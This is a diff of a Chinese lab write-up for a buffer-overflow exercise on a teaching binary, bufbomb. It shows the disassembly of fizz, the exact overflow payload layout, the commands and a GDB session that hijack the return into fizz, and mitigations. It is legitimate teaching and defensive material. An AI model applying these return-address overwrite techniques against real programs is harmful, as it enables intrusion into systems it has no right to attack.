@@ -1,8 +1,8 @@
-# 2.2 fizz（必做）：参数类型正确就代表值有效吗？
+# fizz（必做）：fizz 的整数参数从哪里来？
 
-[实验五 2.2](../实验五.pdf)指定 Level 1 fizz，对应[缓冲区溢出攻击实验说明](../materials/题目_缓冲区溢出攻击.pdf)中的同名关卡。原题要求让 `getbuf` 返回后转到 `fizz`，并让它的整数参数等于 `makecookie` 算出的 cookie。下面的地址、寄存器和输出来自 2026-12-26 的 SSH 复核，userid 为仓库默认的 `20241003223`，cookie 为 `0x6a64d17e`。命令都在 `labs/lab05` 目录运行。
+[实验五 2.2](../实验五.pdf)的 Level 1 要求在 `getbuf` 返回后进入 `fizz`，并且让 `fizz(int val)` 收到的 `val` 等于当前 userid 的 cookie。上一关已经量过：`test` 在 `0x804957f` 调用 `getbuf`，正常返回地址是 `0x8049584`；`getbuf` 的缓冲区从 `$ebp-0x67` 开始，返回地址在偏移 107 的位置。这一关要在返回地址后面再安排一个参数。命令都在 `labs/lab05` 目录运行。
 
-## 1. 先读 `fizz`：它拿哪个槽和 cookie 比
+## 先看 fizz 读哪个位置的值
 
 ```sh
 objdump -M att --no-show-raw-insn --disassemble=fizz materials/bufbomb
@@ -12,23 +12,36 @@ objdump -M att --no-show-raw-insn --disassemble=fizz materials/bufbomb
 08049402 <fizz>:
  8049402: push   %ebp
  8049403: mov    %esp,%ebp
+ 8049405: sub    $0x8,%esp
  8049408: mov    0x8(%ebp),%edx
  804940b: mov    0x804d1a0,%eax
  8049410: cmp    %eax,%edx
  8049412: jne    8049436 <fizz+0x34>
- ...
+ 8049414: sub    $0x8,%esp
+ 8049417: push   0x8(%ebp)
+ 804941a: push   $0x804b062
+ 804941f: call   8049060 <printf@plt>
+ 8049424: add    $0x10,%esp
+ 8049427: sub    $0xc,%esp
  804942a: push   $0x1
  804942c: call   8049dbb <validate>
- ...
+ 8049431: add    $0x10,%esp
+ 8049434: jmp    8049449 <fizz+0x47>
+ 8049436: sub    $0x8,%esp
+ 8049439: push   0x8(%ebp)
  804943c: push   $0x804b080
  8049441: call   8049060 <printf@plt>
- ...
+ 8049446: add    $0x10,%esp
+ 8049449: sub    $0xc,%esp
+ 804944c: push   $0x0
  804944e: call   8049130 <exit@plt>
 ```
 
-`0x8(%ebp)` 是第一个参数 `val`，`0x804d1a0` 存放全局 cookie。`cmp %eax,%edx` 相等时打印 `0x804b062` 处的 `"Fizz!: You called fizz(0x%x)\n"` 并调用 `validate(1)`；不等时打印 `0x804b080` 处的 `"Misfire: You called fizz(0x%x)\n"`。两条路径最后都执行 `exit(0)`，所以退出码本身分不出成功失败。
+`fizz` 的 `mov 0x8(%ebp),%edx` 把它的第一个参数 `val` 读进 `%edx`；`mov 0x804d1a0,%eax` 把全局 cookie 读进 `%eax`。`cmp %eax,%edx` 比较这两个值：相等时零标志为 1，`jne` 不会跳走，于是执行 `0x8049414` 之后的成功分支。成功分支把 `0x804b062` 处的格式串 `"Fizz!: You called fizz(0x%x)\n"` 和 `0x8(%ebp)` 中的 `val` 传给 `printf`，然后以参数 1 调用 `validate`。不相等时走 `0x8049436`，打印 `0x804b080` 处的 `"Misfire: You called fizz(0x%x)\n"`。两条路最后都执行 `exit(0)`，所以退出状态不能说明是否通过，要看 `Fizz!` 还是 `Misfire`，以及有没有 `VALID`。
 
-## 2. 用 `makecookie` 确认这组 userid 的 cookie
+## cookie 的值怎么确定
+
+这一关的参照值是当前 userid 的 cookie。运行：
 
 ```sh
 ./materials/makecookie 20241003223
@@ -38,38 +51,34 @@ objdump -M att --no-show-raw-insn --disassemble=fizz materials/bufbomb
 0x6a64d17e
 ```
 
-这个值与 `bufbomb -u 20241003223` 启动时打印的 `Cookie:` 一致，也是 `fizz` 要比较的 `0x804d1a0` 处的值。`make_payload.py` 的 `--cookie` 正是用来把该值写进输入的。
+这和 `bufbomb -u 20241003223` 启动时打印的 `Cookie:` 相同，也正是 `0x804d1a0` 处的值。`--cookie` 后面要写的就是它。
 
-## 3. 返回地址之后的两个槽分别放什么
+## 返回地址后面的两个槽分别是调用返回地址和 val
 
-上一关量出的 `getbuf` 栈帧仍然有效：缓冲区从 `$ebp-0x67` 开始，返回地址在 `$ebp+4`。这次返回地址要写 `fizz` 的入口 `0x08049402`，按小端序是 `02 94 04 08`。
+`getbuf` 的 `ret` 弹出返回地址后，`%esp` 指向旧 `%ebp+8`。这时让它跳到缓冲区里的机器码，由机器码跳去 `fizz`，还是让 `getbuf` 直接返回到 `fizz` 也可以——本关采用后一种。关键是 `fizz` 的 `push %ebp; mov %esp,%ebp` 会改变 `%ebp` 的基准。
 
-`getbuf` 的 `ret` 之后，`%esp` 指向旧 `%ebp+8`。`fizz` 紧接着执行 `push %ebp` 和 `mov %esp,%ebp`，新的 `%ebp` 等于旧 `%ebp+4`；因此它的 `0x8(%ebp)` 是旧 `%ebp+12`，也就是返回地址之后的**第二个**四字节槽。返回地址之后的第一个槽是 `fizz` 的返回地址；两条分支都 `exit(0)`，不会真的返回，所以填 0 即可。
+设 `getbuf` 的帧指针为旧 `%ebp`。`ret` 跳到 `fizz` 时 `%esp` 等于旧 `%ebp+8`；`push %ebp` 把 `%esp` 减到旧 `%ebp+4`，`mov %esp,%ebp` 把新的 `%ebp` 设为旧 `%ebp+4`。因此 `fizz` 的 `0x8(%ebp)` 是旧 `%ebp+12`，而 `0x4(%ebp)` 是旧 `%ebp+8`：
 
-以缓冲区开头为偏移 0，[make_payload.py](make_payload.py) 拼出的输入是：
+- 偏移 107–110 放 `fizz` 的入口 `0x08049402`，按小端序是 `02 94 04 08`。
+- 偏移 111–114 是 `fizz` 的返回地址槽。`fizz` 的两个分支都调用 `exit(0)`，不会返回到这里，所以填 0。
+- 偏移 115–118 是 `0x8(%ebp)` 读到的 `val`，应填 cookie `0x6a64d17e` 的小端字节 `7e d1 64 6a`。
 
-| 偏移 | 内容 | 作用 |
-|---:|---|---|
-| 0–106 | 107 个 `0x41` | 填满缓冲区，经过保存的 `%ebp` |
-| 107–110 | `02 94 04 08` | 把返回地址改成 `fizz` 入口 |
-| 111–114 | `00 00 00 00` | 占位的 `fizz` 返回地址 |
-| 115–118 | `7e d1 64 6a` | 参数 `val = 0x6a64d17e` |
+以缓冲区首字节为偏移 0，[make_payload.py](make_payload.py) 拼出的布局是：
 
-对应脚本中的四行是：
+| 偏移 | 内容 |
+|---:|---|
+| 0–106 | 107 个 `0x41` |
+| 107–110 | `02 94 04 08`（`fizz` 入口） |
+| 111–114 | `00 00 00 00`（占位返回地址） |
+| 115–118 | `7e d1 64 6a`（`val = cookie`） |
 
-```python
-payload = b"A" * OFFSET_TO_RETURN
-payload += little_endian(FIZZ)
-payload += little_endian(0)
-payload += little_endian(args.cookie)
-```
+这些零字节也能写进栈：`Gets` 使用 `getc` 逐个读字节，只在换行或文件结束时停止，不把输入中的零看作字符串结尾；`hex2raw` 会把文本 `00` 变成真正的零字节。
 
-占位返回地址包含四个零字节。`Gets` 用 `getc` 逐字节读取，只在换行或文件结束时停下，不把输入中的零当作字符串结尾，所以 `hex2raw` 转出的零字节仍会写进栈里。
+## 用原程序确认
 
-## 4. 运行 `bufbomb`：要同时看到 `Fizz!` 和 `VALID`
+[make_payload.py](make_payload.py) 是在偏移 107 后依次追加 `FIZZ`、一个 0 和 `args.cookie`。推完之后，可以这样生成并运行：
 
 ```sh
-cd labs/lab05
 make -B build/t02-fizz.hex
 materials/hex2raw < build/t02-fizz.hex > /tmp/lab05-fizz.raw
 ./materials/bufbomb -u 20241003223 < /tmp/lab05-fizz.raw
@@ -85,15 +94,11 @@ NICE JOB!
 exit=0
 ```
 
-`Fizz!` 后打印的值等于 cookie，接着出现 `VALID` 和 `NICE JOB!`，才说明参数比较通过并调用了 `validate(1)`。把 `--cookie` 改成 `0x6a64d17f` 生成另一份输入，同一个 userid 下会看到：
+`Fizz!` 后打印的值等于 cookie，随后出现 `VALID` 和 `NICE JOB!`，说明 `fizz` 的 `cmp` 走了相等分支并调用了 `validate(1)`。把 `--cookie` 改成 `0x6a64d17f` 生成一份输入，同一个 userid 下会打印 `Misfire: You called fizz(0x6a64d17f)`，进程仍然以 0 退出，却没有 `VALID`。可见 `fizz` 确实检查了值，问题在于这个值来自一段能被 `getbuf` 越界写入改掉的栈内存。
 
-```text
-Type string:Misfire: You called fizz(0x6a64d17f)
-```
+原题示例的 userid `0809NJU064` 对应的 cookie 是 `0x420e0c1b`；用该 cookie 另外生成输入也能通过这一关。仓库把当前学号 `20241003223` 作为全部 Lab5 关卡的默认 userid。
 
-进程仍然以 0 退出，却没有 `VALID`。这条反例说明 `fizz` 确实在比较值；这里的问题不是“参数类型不对”，而是栈上的参数可以被 `getbuf` 的越界写入改掉。
-
-## 5. 在 GDB 里看 `0x8(%ebp)` 的值
+## 在 GDB 里看参数落在正确的位置
 
 ```gdb
 set pagination off
@@ -125,31 +130,10 @@ $3 = 0x6a64d17e
 $4 = 0x6a64d17e
 ```
 
-第一个断点停在 `Gets` 返回之后，`x/3wx $ebp+4` 从返回地址开始读出三个四字节：`fizz` 入口、占位返回地址、参数。第二个断点停在 `fizz` 取参数之前，`$ebp+8` 处的值与全局 cookie 都是 `0x6a64d17e`；执行两次 `si` 后 `%edx` 和 `%eax` 也都是该值，接下来的比较走相等分支。
+第一个断点在 `Gets` 返回后，从 `$ebp+4` 开始读出的三个四字节依次是 `fizz` 入口、占位的返回地址和参数。第二个断点在 `fizz` 的 `0x8049408`，读 `$ebp+8` 得到 `0x6a64d17e`，与 `0x804d1a0` 处的 cookie 相同；执行两次 `si` 后 `%edx` 和 `%eax` 也都是这个值，接下来的 `cmp` 会走相等分支。
 
-## 6. 换成 PDF 示例的 `0809NJU064`，结果相同吗？
+## 有了值检查，为什么还会被绕过
 
-用原题示例里的 userid 再生成一次输入：
-
-```sh
-python3 t02-fizz/make_payload.py --cookie 0x420e0c1b --output /tmp/lab05-fizz-0809.hex
-materials/hex2raw < /tmp/lab05-fizz-0809.hex | ./materials/bufbomb -u 0809NJU064
-```
-
-```text
-Userid: 0809NJU064
-Cookie: 0x420e0c1b
-Type string:Fizz!: You called fizz(0x420e0c1b)
-VALID
-NICE JOB!
-```
-
-cookie 随 userid 改变，不是程序里写死的常量。仓库把当前学号 `20241003223` 作为全部 Lab5 关卡的默认 userid；题面的 `0809NJU064` 是它自己的示例，两者都能通过这一关。
-
-## 7. 为什么只检查参数值还不够
-
-把 `getbuf` 里的 `lea -0x67(%ebp),%eax; push %eax; call Gets` 与 `fizz` 里的 `mov 0x8(%ebp),%edx` 放在一起看：`fizz` 收到的 `val` 来自一个没有长度检查的写入能改到的栈槽。只保留 `val == cookie` 的检查，挡不住把返回地址和参数一起安排好的输入。
-
-要堵住根因，还是把 `Gets` 换成带目标长度的输入函数并检查实际长度；栈金丝雀会在函数返回前发现返回地址和帧指针被改写，PIE 与 ASLR 让写死的地址不再可靠。这里跳转的是程序已有的 `fizz`，没有在栈上执行新指令，所以单靠 NX 不能挡住这条路线。对本题，最直接的修复仍是取消无边界复制。
+`getbuf` 仍使用不检查长度的 `Gets`，而 `fizz` 的 `val` 正好位于返回地址之后的栈槽。只保留 `val == cookie` 的检查，不能阻止别人一并安排返回地址和参数。要堵住根因，应把 `Gets` 换成有长度限制的输入函数并检查实际长度；栈金丝雀能在函数返回前发现返回地址、旧 `%ebp` 被改写；PIE 和 ASLR 会让写死的绝对地址失效。这里跳转到的是程序已有的 `fizz`，不在栈上执行新指令，所以单靠 NX 不能挡住这条路线。
 
 [源码](make_payload.py) · [配套说明](../details/t02-fizz.md) · [上题](../t01-smoke/README.md) · [实验目录](../README.md)
